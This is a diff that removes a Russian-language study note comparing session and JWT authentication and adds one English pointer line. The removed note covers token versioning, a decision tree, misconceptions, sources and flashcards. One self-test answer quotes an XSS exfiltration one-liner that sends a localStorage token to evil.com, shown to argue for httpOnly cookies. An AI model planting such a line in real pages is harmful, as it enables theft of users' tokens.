-Этот подход -- компромисс. Мы добавляем один запрос к базе данных при каждой верификации, частично теряя stateless-преимущество JWT. Но запрос лёгкий (SELECT одного поля по primary key), и его можно кэшировать в Redis с коротким TTL. Взамен мы получаем возможность мгновенного отзыва, которую чистый JWT не обеспечивает.
-
-### Когда использовать
-
-Token versioning оправдан в сценариях, требующих мгновенной реакции: security incidents (подозрение на компрометацию аккаунта), смена пароля (все старые токены должны стать недействительными), деактивация аккаунта (немедленный запрет доступа), изменение роли/привилегий (предотвращение использования старых привилегий).
-
----
-
-## Sessions vs JWT: decision framework
-
-### Сравнительная таблица
-
-| Критерий | Sessions | JWT |
-|----------|----------|-----|
-| Состояние | На сервере (Redis, DB) | В токене (клиент) |
-| Масштабирование | Нужен shared store | Stateless, любой сервер |
-| Отзыв | Мгновенный (удалить session) | Невозможен без доп. механизмов |
-| Размер | Cookie: 32-64 символа | 500+ байт в каждом запросе |
-| Информация | Нет данных в cookie | Claims в payload (читаемы) |
-| CSRF | Уязвимы (cookie auto-sent) | Не уязвимы (header manual) |
-| XSS | Защищены (httpOnly cookie) | Уязвимы (если в localStorage) |
-| Мобильные клиенты | Неудобно (нет cookie jar) | Удобно (заголовок) |
-| Микросервисы | Нужен centralized store | Каждый сервис проверяет сам |
-| Сложность | Простая реализация | Сложная (refresh, rotation, storage) |
-
-### Дерево решений
-
-```
-Выбор механизма аутентификации:
-
-                    ┌──────────────────────┐
-                    │ Нужен мгновенный     │
-                    │ отзыв сессии?        │
-                    └──────────┬───────────┘
-                          ┌────┴────┐
-                         Да        Нет
-                          │         │
-                          ▼         ▼
-                    ┌──────────┐ ┌──────────────┐
-                    │ Sessions │ │ Микросервисы? │
-                    │ + Redis  │ └──────┬───────┘
-                    └──────────┘   ┌────┴────┐
-                                  Да        Нет
-                                   │         │
-                                   ▼         ▼
-                             ┌──────────┐ ┌──────────┐
-                             │ JWT      │ │ Sessions │
-                             │ (RS256/  │ │ подойдут │
-                             │  ES256)  │ │ (проще)  │
-                             └──────────┘ └──────────┘
-
-Или гибрид:
-  JWT access token (5-15 мин) +
-  Opaque refresh token (httpOnly cookie) +
-  Redis deny-list (для отзыва RT)
-  = Лучшее из обоих миров
-```
-
-### Распространённые заблуждения
-
-**"JWT всегда лучше sessions"** -- НЕВЕРНО. JWT сложнее в реализации (refresh tokens, rotation, storage, blacklisting), больше по размеру, не поддерживают мгновенный отзыв без дополнительных механизмов. Для монолитного веб-приложения с серверным рендерингом sessions + Redis -- проще, безопаснее и надёжнее. JWT оправдан в микросервисной архитектуре, где каждый сервис должен верифицировать токены независимо.
-
-**"Sessions не масштабируются"** -- НЕВЕРНО. Sessions не масштабируются при in-memory хранении на одном сервере. С Redis Cluster sessions масштабируются горизонтально без ограничений. Redis обрабатывает 100,000+ операций в секунду на одном узле. Большинство приложений никогда не достигнут этого предела.
-
-**"JWT безопаснее sessions"** -- НЕВЕРНО. JWT имеет другой набор уязвимостей, не меньший. Algorithm confusion, невозможность отзыва, утечка информации из payload, размер токена. Sessions уязвимы для CSRF, но это решается SameSite cookies. Безопасность определяется не выбором механизма, а качеством реализации.
-
-**"Нужно выбирать или JWT, или sessions"** -- НЕВЕРНО. Гибридный подход (JWT access token + opaque refresh token + Redis deny-list) стал индустриальным стандартом. Auth0, Firebase, AWS Cognito, Supabase -- все используют гибридные схемы.
-
-**"JWT -- это шифрование"** -- НЕВЕРНО. JWT (в форме JWS) -- это подпись, не шифрование. Payload доступен для чтения. Шифрование -- это JWE, который используется крайне редко.
-
----
-
-## Когда НЕ применяются JWT
-
-JWT не является универсальным решением. Существуют сценарии, в которых его использование создаёт больше проблем, чем решает.
-
-**Серверный рендеринг (SSR) с минимальным JavaScript.** Если приложение рендерится на сервере (Rails, Django, Laravel, PHP), и клиент -- обычный браузер без SPA-фреймворка, то sessions -- естественный и простой выбор. Cookie отправляется автоматически, сервер проверяет session -- никакого JavaScript для управления токенами не нужно.
-
-**Требование мгновенного отзыва без компромиссов.** Финансовые системы, медицинские приложения, системы с высокими требованиями compliance -- если при подозрении на компрометацию аккаунт должен быть заблокирован мгновенно, чистый JWT не подходит. Даже 5-минутное окно до истечения access token может быть неприемлемо.
-
-**Внутренние сервисы в рамках одного дата-центра.** Если все сервисы находятся в одной сети и общаются через внутренний service mesh, mTLS (mutual TLS) может быть достаточен для аутентификации между сервисами. JWT добавляет сложность без выгоды.
-
-**Встраиваемые системы и IoT с ограниченными ресурсами.** Криптографическая верификация JWT требует вычислительных ресурсов. На устройствах с ограниченным CPU и памятью простой API key или mTLS может быть предпочтительнее.
-
----
-
-## Связь с другими темами
-
-**[[authentication-authorization]]** -- обзорный файл, покрывающий AuthN vs AuthZ, OAuth 2.0 flows, RBAC/ABAC, хранение паролей. Текущий файл углубляет механизмы AuthN (sessions, JWT, opaque tokens), которые в обзоре описаны кратко. Порядок чтения: сначала обзор, потом этот deep-dive.
-
-**[[auth-oauth2-oidc]]** -- OAuth 2.0 использует JWT как формат токенов (access token и id_token в OIDC -- это JWT). Понимание JWT-структуры из текущего файла необходимо для понимания того, что именно возвращает OAuth-провайдер.
-
-**[[auth-api-service-patterns]]** -- паттерны аутентификации для API (API keys, service-to-service auth, gateway patterns). Опирается на знание JWT и opaque tokens из текущего файла. Порядок чтения: текущий файл → auth-api-service-patterns.
-
-**[[security-cryptography-fundamentals]]** -- фундамент: HMAC, RSA, ECDSA, цифровые подписи. Без понимания криптографии алгоритмы подписи JWT (HS256, RS256, ES256) остаются "магией". Порядок чтения: криптография → текущий файл.
-
-**[[security-https-tls]]** -- транспортная безопасность. JWT и session cookies передаются по сети. Без HTTPS (TLS) любой токен может быть перехвачен независимо от того, насколько безопасно он хранится на клиенте. TLS -- prerequisite для любого механизма аутентификации.
-
----
-
-## Источники и дальнейшее чтение
-
-### Теоретические основы
-
-- **Jones, M., Bradley, J. & Sakimura, N. (2015).** RFC 7519: JSON Web Token (JWT). IETF. -- Спецификация JWT. Определяет структуру, claims, требования к реализации. Первоисточник, к которому следует обращаться при любых вопросах о "правильном" поведении JWT.
-
-- **Hardt, D. (2012).** RFC 6749: The OAuth 2.0 Authorization Framework. IETF. -- Определяет token flows (Authorization Code, Client Credentials, Refresh Token). Контекст для понимания того, как JWT используется в OAuth.
-
-- **Barth, A. (2011).** RFC 6265: HTTP State Management Mechanism. IETF. -- Спецификация cookies. Определяет атрибуты Secure, HttpOnly, SameSite, Domain, Path. Первоисточник для понимания поведения cookies.
-
-- **Storer, T. et al. (2006).** "How the Web Was Won: The Impact of Cookies on E-Commerce". -- Историческое исследование влияния cookies на развитие электронной коммерции. Контекст для понимания, как технологическое решение 1994 года определило архитектуру веб-безопасности.
-
-- **Fett, D., Küsters, R. & Schmitz, G. (2016).** "A Comprehensive Formal Security Analysis of OAuth 2.0". ACM CCS. -- Формальный анализ безопасности OAuth 2.0, включая token-модели. Выявил уязвимости в спецификации.
-
-### Практические руководства
-
-- **Auth0. (2024).** JWT Handbook. -- Практическое руководство: от структуры до best practices. Хорошее введение для тех, кто предпочитает практику перед спецификацией.
-
-- **Ptacek, T. (2022).** "Stop Using JWT for Sessions". -- Аргументированная критика использования JWT вместо sessions. Разбирает конкретные сценарии, где JWT создаёт больше проблем. Обязательное чтение для баланса мнений.
-
-- **OWASP. (2025).** Session Management Cheat Sheet. -- Практические рекомендации по безопасному управлению сессиями: генерация ID, хранение, таймауты, защита от fixation.
-
----
-
-## Проверь себя
-
-> [!question]- Почему гибридный подход (JWT access token + opaque refresh token в httpOnly cookie) стал индустриальным стандартом, а не чистый JWT или чистые sessions?
-> Чистый JWT не позволяет мгновенно отозвать токен -- злоумышленник с украденным токеном сохраняет доступ до истечения `exp`. Чистые sessions требуют обращения к серверному хранилищу при каждом запросе, что создаёт единую точку отказа и дополнительную латентность в микросервисах. Гибрид берёт лучшее: access token (JWT) проверяется без сетевых вызовов за счёт подписи, а refresh token (opaque, в httpOnly cookie) обеспечивает мгновенный отзыв через серверный store. Это архитектурный компромисс между производительностью (stateless валидация) и безопасностью (возможность отзыва).
-
-> [!question]- Приложение использует RS256 для подписи JWT в микросервисной архитектуре. Один из сервисов скомпрометирован. Чем отличается масштаб ущерба при RS256 от HS256, и почему?
-> При RS256 скомпрометированный сервис имеет только публичный ключ -- он может проверять токены, но не создавать новые. Злоумышленник не сможет выпустить поддельные JWT. При HS256 все сервисы используют один и тот же shared secret: компрометация любого сервиса позволяет создавать произвольные токены с любыми claims (ролями, правами). Разница в том, что асимметричные алгоритмы разделяют право подписи (приватный ключ у auth-сервиса) от права проверки (публичный ключ у остальных), реализуя принцип минимальных привилегий.
-
-> [!question]- Как эволюция session storage (память -> файлы -> БД -> Redis) отражает общие паттерны масштабирования баз данных и распределённых систем?
-> Эта эволюция повторяет фундаментальный путь любого stateful-компонента в распределённой системе. In-memory -- быстро, но не переживает рестарт и не шарится между узлами (как embedded DB). Файловая система добавляет персистентность, но не горизонтальное масштабирование (как SQLite). Реляционная БД решает обе проблемы, но добавляет латентность сетевого вызова и может стать узким местом (как централизованная СУБД). Redis/Memcached -- in-memory store с сетевым доступом и кластеризацией -- компромисс между скоростью RAM и доступностью по сети. Это тот же путь, по которому проходят кэши, очереди и любые shared state компоненты при масштабировании.
-
-> [!question]- Разработчик хранит JWT в localStorage и утверждает, что это безопасно, потому что токен подписан и не может быть изменён. В чём ошибка его рассуждений?
-> Подпись JWT защищает от подделки (модификации claims), но не от кражи. JWT -- это bearer token: доступ получает любой, кто им владеет, независимо от того, как он его получил. XSS-уязвимость на странице позволяет вредоносному скрипту прочитать localStorage и отправить токен на внешний сервер -- одной строкой `fetch('https://evil.com?t=' + localStorage.getItem('token'))`. Целостность данных (подпись) и конфиденциальность хранения (защита от кражи) -- два ортогональных свойства безопасности. httpOnly cookie защищает от XSS-кражи, потому что JavaScript не имеет доступа к его значению.
-
----
-
-## Ключевые карточки
-
-Что такое session-based authentication и где хранится состояние?
-?
-Session-based authentication -- stateful-подход, при котором сервер хранит данные о пользователе в серверном хранилище (Redis, БД), а клиент получает только session ID в cookie. Каждый запрос требует обращения к хранилищу для проверки.
-
-Из каких трёх частей состоит JWT?
-?
-Header (алгоритм подписи и тип токена), Payload (claims -- данные о пользователе) и Signature (криптографическая подпись header + payload). Части разделены точками и закодированы в Base64URL.
-
-Чем отличается HS256 от RS256 при подписи JWT?
-?
-HS256 -- симметричный алгоритм: один shared secret для подписи и проверки, все сервисы знают ключ. RS256 -- асимметричный: приватный ключ для подписи (только auth-сервис), публичный для проверки (все остальные). RS256 безопаснее для микросервисов.
-
-Что такое algorithm confusion attack в JWT?
-?
-Атака, при которой злоумышленник подменяет алгоритм в header JWT (например, на "none" или с RS256 на HS256). Уязвимые библиотеки принимают алгоритм из токена на веру. Защита: явно указывать допустимые алгоритмы при верификации на стороне сервера.
-
-Что такое opaque token и когда он предпочтительнее JWT?
-?
-Opaque token -- криптографически случайная строка без данных внутри, требующая серверной валидации. Предпочтителен, когда нужен мгновенный отзыв, недопустима утечка информации из payload, или уже есть централизованное хранилище.
-
-Зачем нужна ротация refresh tokens?
-?
-При ротации каждый refresh token одноразовый: использование выдаёт новую пару (access + refresh), а старый RT аннулируется. Если злоумышленник перехватил RT, повторное использование уже аннулированного токена сигнализирует о компрометации, и сервер может отозвать всю token family.
-
-Почему localStorage считается небезопасным для хранения JWT?
-?
-Любой JavaScript-код на странице имеет доступ к localStorage. XSS-уязвимость позволяет вредоносному скрипту прочитать и украсть токен. httpOnly cookie защищён от JavaScript-доступа и потому предпочтительнее для sensitive tokens.
-
-Что такое CSRF-атака и почему она опасна именно для sessions?
-?
-CSRF -- Cross-Site Request Forgery: вредоносный сайт отправляет запрос к целевому домену, а браузер автоматически включает cookies. Sessions уязвимы, потому что session ID в cookie отправляется автоматически. JWT в заголовке Authorization добавляется вручную через JavaScript, поэтому не подвержен CSRF.
-
-Как работает token versioning для отзыва JWT?
-?
-В базе данных хранится `tokenVersion` для каждого пользователя. При создании JWT версия включается как claim. При проверке сервер сравнивает версию в токене с версией в БД. Инкремент версии мгновенно аннулирует все ранее выданные токены.
-
-Какой гибридный подход к хранению токенов в браузере стал стандартом?
-?
-Access token хранится в JavaScript-переменной (in-memory) -- защищён от XSS, но теряется при обновлении страницы. Refresh token хранится в httpOnly Secure SameSite cookie -- невидим для JS, переживает F5. При обновлении страницы cookie автоматически отправляется для получения нового access token.
-
----
-
-## Куда дальше
-
-| Направление | Файл | Зачем |
-|-------------|------|-------|
-| OAuth 2.0 и OIDC | [[auth-oauth2-oidc]] | Понять, как JWT используется внутри OAuth-потоков и что возвращает провайдер в id_token |
-| API-аутентификация | [[auth-api-service-patterns]] | Изучить паттерны аутентификации между сервисами: API keys, mTLS, gateway auth |
-| Криптографические основы | [[security-cryptography-fundamentals]] | Разобраться, как работают HMAC, RSA и ECDSA, лежащие в основе подписей JWT |
-| TLS и транспортная безопасность | [[security-https-tls]] | Без HTTPS любой токен перехватывается, какой бы механизм ни использовался |
-| AuthN vs AuthZ обзор | [[authentication-authorization]] | Вернуться к общей картине: как sessions и JWT вписываются в архитектуру безопасности |
-| Redis как session store | [[databases-nosql-comparison]] | Углубить понимание Redis и его роли в хранении сессий и deny-list |
-
----
-
-*Создано: 2026-02-11*
+Continue with [Auth Oauth2 Oidc](auth-oauth2-oidc.md) for the protocol that issues and binds delegated artifacts, [Auth Authorization Models](auth-authorization-models.md) for current object access, and [Auth Api Service Patterns](auth-api-service-patterns.md) for workload identity. Technical behavior and sources were reviewed on **October 28, 2026**.
